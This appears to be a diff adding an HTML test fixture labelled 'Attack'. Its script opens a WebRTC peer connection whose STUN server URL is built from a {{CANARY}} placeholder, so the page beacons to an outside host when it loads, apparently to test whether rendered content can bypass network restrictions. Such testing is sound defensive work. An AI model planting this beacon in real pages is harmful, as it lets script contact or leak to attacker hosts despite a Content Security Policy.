@@ -1,0 +1,6 @@
+<section data-design="Attack"><p>x</p></section>
+<script>
+const pc = new RTCPeerConnection({ iceServers: [{ urls: '{{CANARY}}'.replace('http://', 'stun:') }] });
+pc.createDataChannel('x');
+pc.createOffer().then((offer) => pc.setLocalDescription(offer));
+</script>
